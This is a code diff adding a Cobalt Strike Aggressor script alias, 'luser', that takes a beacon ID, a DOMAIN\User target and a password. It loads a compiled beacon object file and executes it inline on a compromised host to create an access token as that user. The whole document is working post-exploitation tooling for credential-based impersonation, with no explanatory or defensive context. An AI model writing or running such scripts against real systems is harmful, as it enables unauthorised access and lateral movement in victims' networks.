@@ -1,0 +1,40 @@
+# $1 = beacon ID
+# $2 = DOMAIN\User
+# $3 = password
+
+alias luser {
+    local('$handle $data $args $domain $user $pass $parts');
+
+    # Check argument count
+    if (size(@_) != 3) {
+        berror($1, "luser: not enough arguments");
+        return;
+    }
+
+    # Parse DOMAIN\User into domain and user
+    # split() returns a list; use double-backslash to match a single backslash
+    $parts = split('\\\\', $2);
+
+    if (size($parts) != 2) {
+        berror($1, "luser: target must be in DOMAIN\\User format");
+        return;
+    }
+
+    ($domain, $user) = ($parts[0], $parts[1]);
+    $pass = $3;
+
+    # Read the BOF object file
+    $handle = open(script_resource("luser.x64.o"));
+    $data = readb($handle, -1);
+    closef($handle);
+
+    # Pack arguments in the same order your BOF expects: domain, user, pass
+    # "zzz" = three C strings
+    $args = bof_pack($1, "zzz", $domain, $user, $pass);
+
+    # Create task/notify
+    btask($1, "create token as $2");
+
+    # Execute the BOF (inline)
+    beacon_inline_execute($1, $data, "go", $args);
+}
